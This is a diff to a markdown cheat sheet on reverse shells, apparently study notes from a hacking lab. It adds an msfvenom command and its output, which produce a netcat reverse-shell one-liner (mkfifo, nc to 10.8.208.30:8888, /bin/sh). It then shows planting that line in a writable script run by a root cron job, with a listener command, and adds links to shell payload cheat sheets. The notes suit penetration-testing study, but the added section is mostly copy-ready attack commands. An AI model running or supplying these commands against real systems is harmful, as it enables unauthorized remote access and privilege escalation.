@@ -46,6 +46,7 @@ Each of the methods below is aimed to be a one-liner that you can copy/paste.  A
   - [Staged vs Stageless](#staged-vs-stageless)
   - [Meterpreter](#meterpreter)
   - [Payload Naming Conventions](#payload-naming-conventions)
+    - [Additional notes](#additional-notes)
   - [Metasploit multi/handler](#metasploit-multihandler)
 - [Next Steps](#next-steps)
 - [WebShells](#webshells) 
@@ -620,7 +621,50 @@ Which symbol is used to show that a shell is stageless?
 
 What command would you use to generate a staged `meterpreter` reverse shell for a 64bit Linux target, assuming your own IP was `10.10.10.5`, and you were listening on port `443`? The format for the shell is `elf` and the output filename should be `shell`
 
-    msfvenom -p linux/x64/meterpreter/reverse_tcp -f elf -o shell LHOST=10.10.10.5 LPORt=443
+```commandline
+msfvenom -p linux/x64/meterpreter/reverse_tcp -f elf -o shell LHOST=10.10.10.5 LPORt=443
+```
+
+#### Additional notes
+
+Creating a reverse shell with the `netcat` payload which will output a line ready to copy and paste for example in script on the target machine. This can be very handy if for example a cron job is run as root user where the user has write permissions to the conenct of that script:
+
+````commandline
+┌──(itchy㉿scratchy)-[~/tools]
+└─$ msfvenom -p cmd/unix/reverse_netcat lhost=10.8.208.30 lport=8888 revshell
+
+[-] No platform was selected, choosing Msf::Module::Platform::Unix from the payload
+[-] No arch selected, selecting arch: cmd from the payload
+No encoder specified, outputting raw payload
+Payload size: 89 bytes
+mkfifo /tmp/kdje; nc 10.8.208.30 8888 0</tmp/kdje | /bin/sh >/tmp/kdje 2>&1; rm /tmp/kdje
+````
+
+So for example:
+
+```commandline
+echo "mkfifo /tmp/kdje; nc 10.8.208.30 8888 0</tmp/kdje | /bin/sh >/tmp/kdje 2>&1; rm /tmp/kdje" > /home/user4/Desktop/autoscript.sh
+```
+
+Then run a netcat listener on your host machine:
+
+```commandline
+nc -lvnp 8888
+```
+
+
+To create that file so that you can copy it over to the target machine, we could use `-o` argument. For example:
+
+```commandline
+┌──(itchy㉿scratchy)-[~/tools]
+└─$ msfvenom -p cmd/unix/reverse_netcat lhost=10.8.208.30 lport=8888 -o ncrevshell
+
+[-] No platform was selected, choosing Msf::Module::Platform::Unix from the payload
+[-] No arch selected, selecting arch: cmd from the payload
+No encoder specified, outputting raw payload
+Payload size: 89 bytes
+Saved as: ncrevshell
+```
 
 ### Metasploit multi/handler
 
@@ -782,4 +826,5 @@ ssh -NR 3333:localhost:22 user@yourhost
 * [Payloads all the Things](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Reverse%20Shell%20Cheatsheet.md)
 * <https://www.revshells.com> - Create your reverse shell with this web tool / interface.
 * [Web Reverse Shell](web-reverse-shell)
-* https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Reverse%20Shell%20Cheatsheet.md#powershell
+* [Swissky Bind Shells Cheat Sheet](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Bind%20Shell%20Cheatsheet.md)
+* [PayloadAllThings PowerSheel Cheat Sheet](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Reverse%20Shell%20Cheatsheet.md#powershell)
